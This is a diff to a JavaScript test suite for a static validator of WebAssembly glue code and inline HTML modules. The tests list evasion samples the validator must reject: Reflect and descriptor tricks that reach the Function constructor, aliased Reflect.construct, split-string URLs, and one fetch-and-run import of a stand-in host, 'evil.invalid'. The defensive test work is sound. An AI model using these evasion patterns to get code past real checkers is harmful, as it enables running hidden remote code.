@@ -1818,7 +1818,7 @@ test('DeepSeek transitive alias, computed property, Reflect and split-string vec
     {
       name: 'reflect-get-global-dynamic-key',
       js: 'const good = new URL("d2s_web_bg.wasm", import.meta.url); const U = Reflect.get(globalThis, getKey());',
-      expect: /Reflect property access on a global/,
+      expect: /Reflect get\/has\/set is allowed only|Reflect property access on a global/,
       forbid: ['getKey'],
     },
     {
@@ -1975,7 +1975,7 @@ test('DeepSeek transitive alias, computed property, Reflect and split-string vec
         'function __wbg_has(arg0, arg1) { return Reflect.has(arg0, arg1); }',
         'function __wbg_set(arg0, arg1, arg2) { return Reflect.set(arg0, arg1, arg2); }',
         'const good = new URL("d2s_web_bg.wasm", import.meta.url);',
-        'export { __wbg_get, __wbg_has, __wbg_set, good };',
+        'export { good };',
       ].join('\n') + '\n',
     ),
   });
@@ -2072,4 +2072,237 @@ test('inline HTML module scripts reject transitive aliases, computed eval/Functi
       assert.ok(!result.stderr.includes(forbidden), `${testCase.name}: must not echo ${forbidden}`);
     }
   }
+});
+
+test('Kimi/DeepSeek fresh Reflect and alias assignment vectors rejected in glue and inline HTML', (t) => {
+  const rootDir = tempDir(t, 'kimi-deep-reflect-flow');
+  const good = 'const good = new URL("d2s_web_bg.wasm", import.meta.url);';
+  const jsRejects = [
+    {
+      name: 'reflect-get-sequence-constructor',
+      js: `const F = Reflect.get(Object,(0,"constructor")); F("return import('https://evil.invalid/hidden.js')")(); ${good}`,
+      expect: /Reflect get\/has\/set is allowed only in the exact generated forwarding wrapper shape/,
+      forbid: ['https://evil.invalid', 'constructor', 'hidden.js'],
+    },
+    {
+      name: 'reflect-get-array-keys',
+      js: `const keys=["constructor"]; const F = Reflect.get(Object, keys[0]); ${good}`,
+      expect: /Reflect get\/has\/set is allowed only in the exact generated forwarding wrapper shape/,
+      forbid: ['constructor', 'keys'],
+    },
+    {
+      name: 'reflect-set-string-constructor',
+      js: `const o={}; Reflect.set(o,"constructor",()=>42); ${good}`,
+      expect: /Reflect get\/has\/set is allowed only in the exact generated forwarding wrapper shape/,
+      forbid: ['constructor'],
+    },
+    {
+      name: 'reflect-set-sequence-constructor',
+      js: `const o={}; Reflect.set(o,(0,"constructor"),()=>42); ${good}`,
+      expect: /Reflect get\/has\/set is allowed only in the exact generated forwarding wrapper shape/,
+      forbid: ['constructor'],
+    },
+    {
+      name: 'reflect-assignment-alias-uninitialized',
+      js: `let R; R=Reflect; R.construct(class {},[]); ${good}`,
+      expect: /Reflect access is limited|construct property access/,
+      forbid: ['class {}'],
+    },
+    {
+      name: 'reflect-assignment-alias-cleared-init',
+      js: `let R={}; R=Reflect; R.construct(class {},[]); ${good}`,
+      expect: /Reflect access is limited|construct property access/,
+      forbid: ['class {}'],
+    },
+    {
+      name: 'reflect-construct-via-arrow-call',
+      js: `const U=(()=>Reflect)().construct(class {},[]); ${good}`,
+      expect: /construct property access is rejected|Reflect access is limited/,
+      forbid: ['class {}'],
+    },
+    {
+      name: 'reflect-construct-via-object-member',
+      js: `const o={R:Reflect}; o.R.construct(class {},[]); ${good}`,
+      expect: /construct property access is rejected|Reflect access is limited/,
+      forbid: ['class {}'],
+    },
+    {
+      name: 'reflect-construct-via-conditional-alias',
+      js: `let R=Reflect; if (globalThis.flag) R={}; R.construct(class {},[]); ${good}`,
+      expect: /construct property access is rejected|Reflect access is limited/,
+      forbid: ['class {}'],
+    },
+    {
+      name: 'wrapper-name-aliased-and-invoked',
+      js: `function __wbg_get(arg0,arg1){return Reflect.get(arg0,arg1)} const f=__wbg_get; f(Object,"constructor")("return 1")(); ${good}`,
+      expect: /generated reflection wrapper/,
+      forbid: ['constructor'],
+    },
+    {
+      name: 'wrapper-object-property-invoked',
+      js: `const o={__wbg_get_0123456789abcdef:function(){return handleError(function(arg0,arg1){return Reflect.get(arg0,arg1)},arguments)}}; const f=o.__wbg_get_0123456789abcdef; ${good}`,
+      expect: /generated reflection wrapper/,
+      forbid: ['constructor'],
+    },
+    {
+      name: 'object-get-own-property-names',
+      js: `const names=Object.getOwnPropertyNames(Object.prototype); ${good}`,
+      expect: /Object member API|Object descriptor/,
+    },
+    {
+      name: 'anonymous-wrapper-not-import-table',
+      js: `function handleError(f,args){return f.apply(this,args)} const w=handleError(function(arg0,arg1){return Reflect.get(arg0,arg1)},arguments); ${good}`,
+      expect: /Reflect get\/has\/set is allowed only in the exact generated forwarding wrapper shape/,
+    },
+    {
+      name: 'assigned-anonymous-reflect-wrapper',
+      js: `const w=function(arg0,arg1){return Reflect.get(arg0,arg1)}; ${good}`,
+      expect: /Reflect get\/has\/set is allowed only in the exact generated forwarding wrapper shape/,
+    },
+    {
+      name: 'reflect-get-sequence-func',
+      js: `const F=Reflect.get(function(){}, (0,"constructor")); F("return 1")(); ${good}`,
+      expect: /Reflect get\/has\/set is allowed only in the exact generated forwarding wrapper shape/,
+      forbid: ['constructor'],
+    },
+    {
+      name: 'reflect-get-mutated-let',
+      js: `let k="constructor"; k+=""; const F=Reflect.get(function(){}, k); ${good}`,
+      expect: /Reflect get\/has\/set is allowed only in the exact generated forwarding wrapper shape/,
+      forbid: ['constructor'],
+    },
+    {
+      name: 'reflect-get-logical-property',
+      js: `let k="constructor"; const F=Reflect.get(function(){}, k||""); ${good}`,
+      expect: /Reflect get\/has\/set is allowed only in the exact generated forwarding wrapper shape/,
+      forbid: ['constructor'],
+    },
+    {
+      name: 'reflect-get-helper-function',
+      js: `function g(k){return Reflect.get(function(){},k)} const F=g("constructor"); ${good}`,
+      expect: /Reflect get\/has\/set is allowed only in the exact generated forwarding wrapper shape/,
+      forbid: ['constructor'],
+    },
+    {
+      name: 'bare-get-own-property-descriptor',
+      js: `const F=getOwnPropertyDescriptor(Object.getPrototypeOf(function(){}),"constructor").value; ${good}`,
+      expect: /bare descriptor\/property-definition helpers are not supported/,
+      forbid: ['constructor'],
+    },
+    {
+      name: 'object-get-own-property-descriptor',
+      js: `const F=Object.getOwnPropertyDescriptor(Object.getPrototypeOf(function(){}),"constructor").value; ${good}`,
+      expect: /Object descriptor|Object\. descriptor|getOwnPropertyDescriptor/,
+      forbid: ['constructor'],
+    },
+    {
+      name: 'reflect-get-object-property-constant',
+      js: `const o={a:"con"+"structor"}; const F=Reflect.get(function(){},o.a); ${good}`,
+      expect: /Reflect get\/has\/set is allowed only in the exact generated forwarding wrapper shape/,
+      forbid: ['constructor'],
+    },
+    {
+      name: 'mutated-concat-two-unknowns',
+      js: `let a="evil.wa";a+="";let b="sm";b+=""; const s=a+b; ${good}`,
+      expect: /dynamic concatenation has no statically resolved pieces/,
+      forbid: ['evil.wa', 'evil'],
+    },
+    {
+      name: 'helper-concat-strings',
+      js: `function j(x,y){return x+y} const s=j("evil.wa","sm"); ${good}`,
+      expect: /dynamic concatenation has no statically resolved pieces/,
+      forbid: ['evil.wa', 'evil'],
+    },
+    {
+      name: 'helper-concat-split-wasm',
+      js: `function j(x,y){return x+y} const s=j("evil.","wasm"); ${good}`,
+      expect: /dynamic concatenation has no statically resolved pieces/,
+      forbid: ['evil.', 'wasm'],
+    },
+  ];
+  for (const testCase of jsRejects) {
+    const pages = join(rootDir, `js-${testCase.name}`);
+    writeValidPages(pages, { 'd2s_web.js': Buffer.from(`${testCase.js}\n`) });
+    const result = runCli(['--root', pages]);
+    assert.equal(result.status, 1, `${testCase.name}: ${result.stdout}\n${result.stderr}`);
+    assert.match(result.stderr, /\[ERR_JS_(?:MODULE_SHAPE|WASM_REF)\]/);
+    assert.match(result.stderr, testCase.expect, testCase.name);
+    for (const forbidden of testCase.forbid ?? []) {
+      assert.ok(!result.stderr.includes(forbidden), `${testCase.name}: must not echo ${forbidden}`);
+    }
+  }
+
+  // Inline HTML module mirrors (using a valid module import to the glue).
+  const inlineRejects = [
+    {
+      name: 'inline-reflect-sequence-get',
+      js: `const F=Reflect.get(Object,(0,"constructor")); F("return 1")();`,
+      expect: /Reflect get\/has\/set is allowed only in the exact generated forwarding wrapper shape/,
+      forbid: ['constructor'],
+    },
+    {
+      name: 'inline-reflect-set',
+      js: `const o={}; Reflect.set(o,"constructor",()=>42);`,
+      expect: /Reflect get\/has\/set is allowed only in the exact generated forwarding wrapper shape/,
+      forbid: ['constructor'],
+    },
+    {
+      name: 'inline-reflect-assignment-alias',
+      js: `let R; R=Reflect; R.construct(class {},[]);`,
+      expect: /Reflect access is limited|construct property access/,
+      forbid: ['class {}'],
+    },
+    {
+      name: 'inline-descriptor-recovery',
+      js: `const F=Object.getOwnPropertyDescriptor(Object.getPrototypeOf(function(){}),"constructor").value;`,
+      expect: /Object descriptor/,
+      forbid: ['constructor'],
+    },
+    {
+      name: 'inline-helper-concat',
+      js: `function j(x,y){return x+y} const s=j("evil.wa","sm");`,
+      expect: /dynamic concatenation has no statically resolved pieces/,
+      forbid: ['evil.wa', 'evil'],
+    },
+  ];
+  for (const testCase of inlineRejects) {
+    const pages = join(rootDir, `html-${testCase.name}`);
+    const html = `<script type="module">import("./d2s_web.js"); ${testCase.js}</script>`;
+    writeValidPages(pages, { 'index.html': Buffer.from(html) });
+    const result = runCli(['--root', pages]);
+    assert.equal(result.status, 1, `${testCase.name}: ${result.stdout}\n${result.stderr}`);
+    assert.match(result.stderr, /\[ERR_HTML_JS_REF\] "index\.html"/, testCase.name);
+    assert.match(result.stderr, testCase.expect, testCase.name);
+    for (const forbidden of testCase.forbid ?? []) {
+      assert.ok(!result.stderr.includes(forbidden), `${testCase.name}: must not echo ${forbidden}`);
+    }
+  }
+
+  // Explicit clear after a Reflect alias should not restore mirror alias
+  // status: R is a known object after R={} and non-Reflect construct use is
+  // not rejected as reflection.
+  const clearedPages = join(rootDir, 'cleared-alias-not-reflect');
+  writeValidPages(clearedPages, {
+    'd2s_web.js': Buffer.from(`let R=Reflect; R={}; R.construct(class {},[]); ${good}\n`),
+  });
+  const clearedResult = runCli(['--root', clearedPages]);
+  assert.equal(clearedResult.status, 0, `${clearedResult.stdout}\n${clearedResult.stderr}`);
+
+  // Generated-style forwarding wrapper positives (including Object descriptor
+  // wrapper) remain allowed.
+  const wrapperPages = join(rootDir, 'allowed-forwarders');
+  writeValidPages(wrapperPages, {
+    'd2s_web.js': Buffer.from(
+      [
+        'function __wbg_get(arg0, arg1) { return Reflect.get(arg0, arg1); }',
+        'function __wbg_has(arg0, arg1) { return Reflect.has(arg0, arg1); }',
+        'function __wbg_set(arg0, arg1, arg2) { return Reflect.set(arg0, arg1, arg2); }',
+        'function __wbg_getOwnPropertyDescriptor(arg0, arg1) { const ret = Object.getOwnPropertyDescriptor(arg0, arg1); return ret; }',
+        'const good = new URL("d2s_web_bg.wasm", import.meta.url);',
+        'export { good };',
+      ].join('\n') + '\n',
+    ),
+  });
+  const wrapperResult = runCli(['--root', wrapperPages]);
+  assert.equal(wrapperResult.status, 0, `${wrapperResult.stdout}\n${wrapperResult.stderr}`);
 });
